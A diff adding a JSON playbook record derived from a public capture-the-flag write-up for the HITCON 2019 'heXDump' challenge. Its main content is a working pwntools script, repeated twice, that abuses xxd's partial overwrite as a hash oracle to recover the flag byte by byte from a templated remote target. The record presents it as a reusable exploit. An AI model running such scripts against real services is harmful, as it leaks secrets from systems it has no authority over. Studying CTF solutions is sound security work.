@@ -1,0 +1,154 @@
+{
+  "id": "pwning-public-writeup-3249644c56b0",
+  "technique_id": "TECH-F91B6DB2410EC5E8",
+  "name": "heXDump",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Hitcon 2019",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "The overall idea of the exploit is that if we send non-hex characters to xxd,\nthen xxd will not overwrite the rest of the file, so we can keep on trying\nprefixes by partial overwriting the flag, and if they hash to the same thing\nas the flag then that must be the prefix of the flag.  Go byte-by-byte until\nwe recovered the full thing.",
+  "concept": "The overall idea of the exploit is that if we send non-hex characters to xxd,\nthen xxd will not overwrite the rest of the file, so we can keep on trying\nprefixes by partial overwriting the flag, and if they hash to the same thing\nas the flag then that must be the prefix of the flag.  Go byte-by-byte until\nwe recovered the full thing.",
+  "objective": "Use the documented heXDump script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "heXDump",
+    "miscellaneous"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "pwning/public-writeup",
+    "url": "https://github.com/pwning/public-writeup/blob/f335f8e27289ab8cc74a0bb76006b4c852e37af5/hitcon2019/heXDump/solve.py",
+    "author": "pwning",
+    "license": "not stated",
+    "path": "hitcon2019/heXDump/solve.py",
+    "commit": "f335f8e27289ab8cc74a0bb76006b4c852e37af5",
+    "retrieved_at": "2026-11-26T14:02:10.332794+00:00",
+    "content_sha256": "fbc7bdac949104b5da4a13632d4a3ab55cc6430159a6c6aa7e6eef232f228b14",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "2551f36c9d4766a4387ca19800a12a25e00f4412bbced6b45f9b06ce083c7e9f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/pwning/public-writeup/blob/f335f8e27289ab8cc74a0bb76006b4c852e37af5/hitcon2019/heXDump/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/pwning/public-writeup/blob/f335f8e27289ab8cc74a0bb76006b4c852e37af5/hitcon2019/heXDump/solve.py"
+  ],
+  "source_repository": "pwning/public-writeup",
+  "author": "pwning",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:02:10.332826+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "heXDump",
+      "miscellaneous"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "The overall idea of the exploit is that if we send non-hex characters to xxd,\nthen xxd will not overwrite the rest of the file, so we can keep on trying\nprefixes by partial overwriting the flag, and if they hash to the same thing\nas the flag then that must be the prefix of the flag.  Go byte-by-byte until\nwe recovered the full thing.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "hexdump",
+      "phase": "exploitation",
+      "title": "heXDump",
+      "action": "Run the documented heXDump script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "\"\"\"\nThe overall idea of the exploit is that if we send non-hex characters to xxd,\nthen xxd will not overwrite the rest of the file, so we can keep on trying\nprefixes by partial overwriting the flag, and if they hash to the same thing\nas the flag then that must be the prefix of the flag.  Go byte-by-byte until\nwe recovered the full thing.\n\"\"\"\n\nfrom pwn import *\n\nr = remote(\"{target_ip}\", 21700)\n\n# write the flag into our file\nr.sendlineafter(b\"quit\\n\", \"1337\")\n# read the hash of the flag\nr.sendlineafter(b\"quit\\n\", \"2\")\ntarget = r.recvuntil(\"\\n\")\nprint(\"TARGET\")\nprint(target)\n\n# we know the flag starts with \"hitcon\"\nknown = b\"hitcon\"\n\nimport binascii\nimport string\n\nwhile True:\n\tpre = len(known)\n\tprint(known)\n\t# check every potential next printable character in the flag for if it yields\n\t# the target hash (i.e. we have a correct prefix to flag)\n\tfor potential in bytes(string.printable, \"utf-8\"):\n\t\t# for some reason, xxd -r partial overwrites if you throw\n\t\t# non-hex characters at the end of your input, so we partial\n\t\t# overwrite with every possible beginning byte then check\n\t\t# the hash\n\t\ttrial = binascii.hexlify(known + bytes([potential])) + b\"........\"\n\t\tr.sendline(\"1\")\n\t\tr.sendline(trial)\n\t\tr.sendline(\"2\")\n\tfor potential in bytes(string.printable, \"utf-8\"):\n\t\tr.recvuntil(b\"quit\\n\")\n\t\tr.recvuntil(\"format)\\n\")\n\t\tr.recvuntil(b\"quit\\n\")\n\t\tresult = r.recvuntil(\"\\n\")\n\t\tprint(result)\n\t\tif result == target:\n\t\t\tprint(\"GOT ONE:\")\n\t\t\tknown += bytes([potential])\n\tif pre == len(known):\n\t\t# if we didn't add something to our known prefix, then we\n\t\t# have the entire flag\n\t\tbreak\n\nprint(known)",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "The overall idea of the exploit is that if we send non-hex characters to xxd,\nthen xxd will not overwrite the rest of the file, so we can keep on trying\nprefixes by partial overwriting the flag, and if they hash to the same thing\nas the flag then that must be the prefix of the flag.  Go byte-by-byte until\nwe recovered the full thing.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "hexdump",
+      "phase": "exploitation",
+      "title": "heXDump",
+      "action": "Run the documented heXDump script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "\"\"\"\nThe overall idea of the exploit is that if we send non-hex characters to xxd,\nthen xxd will not overwrite the rest of the file, so we can keep on trying\nprefixes by partial overwriting the flag, and if they hash to the same thing\nas the flag then that must be the prefix of the flag.  Go byte-by-byte until\nwe recovered the full thing.\n\"\"\"\n\nfrom pwn import *\n\nr = remote(\"{target_ip}\", 21700)\n\n# write the flag into our file\nr.sendlineafter(b\"quit\\n\", \"1337\")\n# read the hash of the flag\nr.sendlineafter(b\"quit\\n\", \"2\")\ntarget = r.recvuntil(\"\\n\")\nprint(\"TARGET\")\nprint(target)\n\n# we know the flag starts with \"hitcon\"\nknown = b\"hitcon\"\n\nimport binascii\nimport string\n\nwhile True:\n\tpre = len(known)\n\tprint(known)\n\t# check every potential next printable character in the flag for if it yields\n\t# the target hash (i.e. we have a correct prefix to flag)\n\tfor potential in bytes(string.printable, \"utf-8\"):\n\t\t# for some reason, xxd -r partial overwrites if you throw\n\t\t# non-hex characters at the end of your input, so we partial\n\t\t# overwrite with every possible beginning byte then check\n\t\t# the hash\n\t\ttrial = binascii.hexlify(known + bytes([potential])) + b\"........\"\n\t\tr.sendline(\"1\")\n\t\tr.sendline(trial)\n\t\tr.sendline(\"2\")\n\tfor potential in bytes(string.printable, \"utf-8\"):\n\t\tr.recvuntil(b\"quit\\n\")\n\t\tr.recvuntil(\"format)\\n\")\n\t\tr.recvuntil(b\"quit\\n\")\n\t\tresult = r.recvuntil(\"\\n\")\n\t\tprint(result)\n\t\tif result == target:\n\t\t\tprint(\"GOT ONE:\")\n\t\t\tknown += bytes([potential])\n\tif pre == len(known):\n\t\t# if we didn't add something to our known prefix, then we\n\t\t# have the entire flag\n\t\tbreak\n\nprint(known)",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:02:10.770693+00:00",
+  "updated_at": "2026-11-26T14:02:10.770709+00:00"
+}
